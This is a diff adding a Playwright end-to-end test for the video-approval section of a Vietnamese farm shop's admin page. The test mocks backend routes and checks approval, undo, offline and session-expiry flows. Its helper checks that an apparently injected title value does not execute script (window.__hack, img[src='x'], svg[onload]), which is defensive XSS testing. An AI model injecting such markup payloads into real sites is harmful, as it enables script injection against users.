+ const N=JSON.parse(fs.readFileSync(D+'assets/video.json','utf8')).web[0].nhom[0],kho={web:[v(V(1),'Video đang có',{nhom:[N]})],cho:[v(V(2),'Cách trồng tre',{nhom:[N]}),v(V(3),DOC,{nhom:[]})],bo_qua:[v(V(4),'Nuôi dê '+DOC,{nhom:[],ly_do:DOC})],vuong:{[V(5)]:DOC}};let cu=true,mang=true,tep=true,gui=[];
+ m.ql.run('MailApp.getRemainingDailyQuota=()=>1;UrlFetchApp.getRequest=()=>1;caiDatQuanLy()');
+ await c.route('**/*',r=>{const u=new URL(r.request().url()),q=r.request(),f=D+decodeURIComponent(u.pathname.slice(1));
+  if(u.host==='script.google.com'){const o=JSON.parse(q.postData());if(!mang&&o.action==='video')return r.abort();if(o.action==='video')gui.push(o);const t=m.ql.post(o);if(cu)delete t.videos;return r.fulfill({headers:{'access-control-allow-origin':'*'},json:t})}
+  if(u.host!=='nongtraihanhphuc.com')return r.abort();
+  if(f.endsWith('assets/video.json'))return tep?r.fulfill({json:kho}):r.fulfill({status:503,body:'bận'});if(f.endsWith('shop-config.js'))return r.fulfill({contentType:'text/javascript',body:CH.replace(/SHOP_ADMIN_API = "[^"]*"/,'SHOP_ADMIN_API = "'+ADMIN+'"')});
+  return fs.existsSync(f)?r.fulfill({path:f}):r.fulfill({status:404})});
+ const g=await c.newPage();g.on('pageerror',e=>errs.push('video that: '+e.message));const muc=g.locator('#ql-nav a[href="#video"]'),vao=async()=>{await g.click('.login .btn');await g.waitForSelector('.code');await g.fill('.code',maVao(m))},bang=()=>m.ql.post({action:'ds',token:tk}).videos.map(x=>[x.id,x.co,x.nhom]);
+ await g.goto(U+'quan-ly.html');await vao();await g.waitForSelector('.row');A(await muc.isHidden(),'máy chủ bản cũ chưa có phần video thì không hiện mục này');A.equal(await g.locator('#hoi .hoi').count(),0);await g.goto(U+'quan-ly.html#video');await g.reload();await g.waitForSelector('.row');A(/Sản phẩm/.test(await g.textContent('h1')));
+ cu=false;tep=false;await g.reload();await g.waitForSelector('#vd .empty');A(/Chưa tải được danh sách video/.test(await g.textContent('#vd')));tep=true;await g.click('#vd [data-a=tai]');await g.waitForSelector('#hoi .hoi');const tk=await g.evaluate(()=>JSON.parse(localStorage.getItem('nthp_ql_phien')));
+ const sach=async n=>{A.equal(await g.evaluate(()=>window.__hack),undefined,'mã độc chạy được: '+n);A.equal(await g.locator('img[src="x"],svg[onload]').count(),0,n);await tran(g,n)};await g.click('#vd-bo summary');await sach('câu hỏi');A((await g.textContent('.hoi[data-id='+V(3)+'] h3'))===DOC);await g.screenshot({path:O+'dt-video.jpg',type:'jpeg',fullPage:true});
+ mang=false;await nut(g,V(2),'co');await g.waitForFunction(()=>/Không kết nối được/.test(document.querySelector('#toast').textContent));A.deepEqual((await the(g)).sort(),[V(2),V(3)],'mất mạng thì câu hỏi còn nguyên');A.deepEqual(bang(),[]);mang=true;
+ await nut(g,V(2),'co');await g.waitForSelector('#toast:has-text("thường trong khoảng 1 giờ")');A.deepEqual(gui.at(-1),{action:'video',token:tk,id:V(2),ten:'Cách trồng tre',co:true,nhom:N});A.deepEqual(m.ql.get({video:'1'}).video,[{id:V(2),co:true,nhom:N}]);A.equal(await tt(g,V(2)),'Đang chờ lên web');
+ await g.click('#toast button');await g.waitForFunction(i=>document.querySelector('.hoi[data-id="'+i+'"]'),V(2));await g.waitForSelector('#toast:has-text("Đã hoàn tác")');A.deepEqual(bang(),[[V(2),null,'']]);m.tua(61e3);A.deepEqual(m.ql.get({video:'1'}).video,[]);
+ await nut(g,V(3),'khong');await g.waitForSelector('#toast:has-text("không lên web")');await nut(g,V(2),'co');await g.waitForFunction(()=>!document.querySelector('.hoi'));await g.waitForSelector('#toast:has-text("khoảng 1 giờ")');A.deepEqual(bang(),[[V(2),true,N],[V(3),false,'']]);await sach('danh sách');
+ // lượt sau máy đưa lên: trang quản lý biết video đã ở trên web; video Ngài đồng ý mà khách chưa xem được thì nói rõ
+ A(m.ql.post({action:'video',token:tk,id:V(5),ten:DOC,co:true,nhom:N}).ok);kho.web.unshift(kho.cho.shift());kho.cho=[];await g.reload();await g.waitForSelector('#vd .row');A.equal(await tt(g,V(2)),'Đang hiện trên web');A.equal(await tt(g,V(5)),'Chưa lên được: '+DOC);A.equal(await so(g),0);await sach('sau khi lên web');
+ // hết phiên đúng lúc bấm: về màn hình đăng nhập, vào lại thì câu hỏi còn nguyên
+ kho.cho=[v(V(6),'Video mới nữa',{nhom:[N]})];await g.reload();await g.waitForSelector('.hoi');m.tua(31*864e5);await nut(g,V(6),'co');await g.waitForSelector('.login');await vao();await g.waitForSelector('.hoi');A.deepEqual(await the(g),[V(6)]);
+ console.log('video OK');await c.close();
+}
 (async()=>{await new Promise(k=>srv.listen(0,k));U0='http://localhost:'+srv.address().port+'/';const b=await chromium.launch();
- const BAI={pc:()=>demo(b,'pc',{width:1360,height:860}),dt:()=>demo(b,'dt',{width:390,height:844}),prod:()=>prod(b),bang:()=>bang(b),bai:()=>bai(b),khach:()=>khach(b),trang:()=>trang(b),seo:()=>seo(b),chu:()=>chu(b)},chon=process.argv.slice(2);
+ const BAI={pc:()=>demo(b,'pc',{width:1360,height:860}),dt:()=>demo(b,'dt',{width:390,height:844}),prod:()=>prod(b),bang:()=>bang(b),bai:()=>bai(b),khach:()=>khach(b),trang:()=>trang(b),seo:()=>seo(b),chu:()=>chu(b),khoa:()=>khoa(b),video:()=>video(b)},chon=process.argv.slice(2);
  const r=await Promise.allSettled((chon.length?chon:Object.keys(BAI)).map(x=>BAI[x]()));
  r.forEach(x=>x.reason&&console.log(x.reason.stack.slice(0,900)));console.log('Lỗi trên trang:',[...new Set(errs)]);await b.close();srv.close();process.exitCode=errs.length||r.some(x=>x.reason)?1:0})();
